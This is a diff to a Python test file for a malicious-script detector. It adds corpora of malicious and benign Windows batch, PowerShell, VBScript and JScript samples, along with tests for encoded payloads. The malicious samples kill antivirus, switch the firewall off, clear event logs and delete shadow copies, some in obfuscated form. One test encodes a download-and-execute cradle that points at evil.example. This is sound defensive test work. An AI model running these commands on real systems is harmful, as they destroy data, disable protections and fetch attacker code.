@@ -51,6 +51,30 @@ MALICIOUS_SCRIPTS = {
     "full_path_cmd": 'C:\\Windows\\System32\\cmd.exe /c "reg delete HKLM\\SYSTEM /f"\n',
     "comspec_wrapper": '%comspec% /c vssadmin delete shadows /all /quiet\n',
     "ps_userprofile_wipe": "Remove-Item -Recurse -Force $env:USERPROFILE\n",
+    "av_kill_fi_taskkill": 'taskkill /f /fi "imagename eq MsMpEng.exe"\n',
+    "av_defender_service_stop": 'net stop "Windows Defender Antivirus Service"\n',
+    "reg_defender_exclusions": 'reg add "HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths" /v C:\\temp /t REG_SZ /d C:\\temp /f\n',
+    "netsh_firewall_off": "netsh advfirewall set allprofiles state off\n",
+    "wmic_av_terminate": 'wmic process where "name=\'MsMpEng.exe\'" call terminate\n',
+    "schtasks_security_delete": 'schtasks /delete /tn "Microsoft\\Windows\\Defender\\Scan" /f\n',
+    "bitlocker_off": "manage-bde -off C:\n",
+    "wevtutil_clear_security": "wevtutil cl Security\n",
+    "cipher_wipe_free": "cipher /w:C:\\\n",
+    "fsutil_delete_journal": "fsutil usn deletejournal /d C:\n",
+    "taskkill_wildcard": "taskkill /f /im *\n",
+    "ps_firewall_profile_off": "Set-NetFirewallProfile -Profile Domain,Public,Private -Enabled False\n",
+    "ps_bitlocker_disable": 'Disable-BitLocker -MountPoint "C:"\n',
+    "ps_clear_eventlog": "Clear-EventLog -LogName Security\n",
+    "ps_herestring_iex": '$cmd = @"\nvssadmin delete shadows /all /quiet\n"@\nInvoke-Expression $cmd\n',
+    "ps_string_concat_iex": "powershell -c \"$a='vssadmin'; $b=' delete shadows /all /quiet'; iex ($a+$b)\"\n",
+    "ps_char_iex": "iex ([char]118+[char]115+[char]115+[char]97+[char]100+[char]109+[char]105+[char]110+' delete shadows /all /quiet')\n",
+    "ps_b64_var_iex": "$b = 'dnNzYWRtaW4gZGVsZXRlIHNoYWRvd3MgL2FsbCAvcXVpZXQ='\niex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))\n",
+    "vbs_chr_run": 'Set sh = CreateObject("WScript.Shell")\r\nsh.Run Chr(99)&Chr(109)&Chr(100)&" /c vssadmin delete shadows /all /quiet", 0\r\n',
+    "js_fromcharcode_run": 'var sh = new ActiveXObject("WScript.Shell");\r\nvar c = String.fromCharCode(118,115,115,97,100,109,105,110,32,100,101,108,101,116,101,32,115,104,97,100,111,119,115,32,47,97,108,108,32,47,113);\r\nsh.Run(c);\r\n',
+    "vbs_fso_deletefolder": 'Set fso = CreateObject("Scripting.FileSystemObject")\r\nfso.DeleteFolder "C:\\Windows\\System32", True\r\n',
+    "certutil_decode_exec_file": "certutil -decode payload.b64 payload.ps1 & powershell -ExecutionPolicy Bypass -File payload.ps1\n",
+    "icacls_system_grant": "icacls C:\\Windows\\System32 /grant Everyone:F /T /C\n",
+    "takeown_system32": "takeown /f C:\\Windows\\System32 /r /d y\n",
 }
 
 BENIGN_SCRIPTS = {
@@ -87,6 +111,22 @@ BENIGN_SCRIPTS = {
     "wmic_list_shadow": "wmic shadowcopy list\n",
     "ps_block_benign": 'powershell -Command "& { Get-Service WinDefend }"\n',
     "start_user_txt": "start C:\\Users\\Public\\readme.txt\n",
+    "ps_herestring_doc": '$help = @"\nUsage: vssadmin delete shadows /all /quiet bcdedit /delete {current}\n"@\nWrite-Host $help\n',
+    "ps_herestring_write": 'Write-Output @"\nvssadmin delete shadows /all\n"@\n',
+    "ps_assign_only": "$cmd = 'vssadmin delete shadows /all /quiet'\nWrite-Host $cmd\n",
+    "ps_string_bare": "$note = 'bcdedit /delete {current} /f'; $note\n",
+    "ps_download_only": "$u='https://example.com/app.zip'; Invoke-WebRequest $u -OutFile C:\\Temp\\app.zip\n",
+    "ps_exclusion_query": "Get-MpPreference | Select-Object ExclusionPath\n",
+    "ps_normal_schtasks": 'schtasks /create /tn "MyBackup" /tr "C:\\Scripts\\backup.cmd" /sc daily /st 02:00\n',
+    "ps_normal_run_reg": 'reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v OneDrive /t REG_SZ /d "C:\\Program Files\\OneDrive\\OneDrive.exe" /f\n',
+    "js_custom_run": "function run(x) { console.log(x); }\nrun('hello world');\n",
+    "js_obj_run": "class Runner { run(cmd) { return cmd.length; } }\nconst r = new Runner(); r.run('vssadmin delete shadows');\n",
+    "vbs_wmi_execquery": 'Set wmi = GetObject("winmgmts:")\nSet procs = wmi.ExecQuery("SELECT * FROM Win32_Process")\nFor Each p In procs\nWScript.Echo p.Name\nNext\n',
+    "hta_plain_run": '<html><script language="javascript">\nfunction run(x) { return x + 1; }\nrun(1);\n</script></html>\n',
+    "ps_b64_decode_print": "$s=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('aGVsbG8gd29ybGQ=')); Write-Host $s\n",
+    "ps_herestring_url_doc": '$doc = @"\nDownload from https://example.com using Invoke-WebRequest\n"@\nWrite-Host $doc\n',
+    "icacls_build_folder": "icacls C:\\Build\\out /grant Everyone:F /T /C\n",
+    "icacls_program_files_app": "icacls \"C:\\Program Files\\MyApp\" /grant Everyone:F /T /C\n",
 }
 
 
@@ -116,7 +156,13 @@ def test_cmd_bat_infected_content_without_extension_is_detected() -> None:
 def test_malicious_script_corpus_detected(name: str, script: str) -> None:
     suffix = (
         ".vbs" if name.startswith("vbs_")
-        else (".ps1" if name.startswith(("powershell_", "ps_")) else ".bat")
+        else (
+            ".ps1" if name.startswith(("powershell_", "ps_"))
+            else (
+                ".js" if name.startswith("js_")
+                else (".hta" if name.startswith("hta_") else ".bat")
+            )
+        )
     )
     res = analyze_text(script, filename=f"{name}{suffix}")
     assert res.verdict in ("suspicious", "malicious"), (name, res.to_dict())
@@ -127,7 +173,13 @@ def test_malicious_script_corpus_detected(name: str, script: str) -> None:
 def test_benign_script_corpus_has_no_false_positive(name: str, script: str) -> None:
     suffix = (
         ".vbs" if name.startswith("vbs_")
-        else (".ps1" if name.startswith(("ps_", "powershell_")) else ".bat")
+        else (
+            ".ps1" if name.startswith(("ps_", "powershell_"))
+            else (
+                ".js" if name.startswith("js_")
+                else (".hta" if name.startswith("hta_") else ".bat")
+            )
+        )
     )
     if name == "non_script_js":
         suffix = ".js"
@@ -193,6 +245,34 @@ def test_gzip_compressed_encoded_command_is_decoded() -> None:
     res = analyze_text(ps, filename="packed.ps1")
     assert res.verdict == "malicious"
     assert "intent_shadow_wipe" in res.signals
+    assert any(f.decoded for f in res.findings)
+
+
+def test_schtasks_encoded_payload_is_decoded_and_detected() -> None:
+    payload = "vssadmin delete shadows /all /quiet"
+    enc = base64.b64encode(payload.encode("utf-16-le")).decode()
+    script = (
+        'schtasks /create /tn "Updater" /tr "powershell -NoP -W Hidden -Enc '
+        + enc
+        + '" /sc minute /mo 5\n'
+    )
+    res = analyze_text(script, filename="task.bat")
+    assert res.verdict in ("suspicious", "malicious")
+    assert "intent_shadow_wipe" in res.signals
+    assert "intent_persist_schtasks_payload" in res.signals
+
+
+def test_full_path_powershell_hidden_encoded_download_is_detected() -> None:
+    payload = "IEX (iwr http://evil.example/payload.ps1)"
+    enc = base64.b64encode(payload.encode("utf-16-le")).decode()
+    script = (
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe "
+        f"-NoP -W Hidden -EncodedCommand {enc}\n"
+    )
+    res = analyze_text(script, filename="stage.bat")
+    assert res.verdict in ("suspicious", "malicious")
+    assert "intent_download_ps" in res.signals
+    assert "intent_inline_exec" in res.signals
     assert any(f.decoded for f in res.findings)
 
 
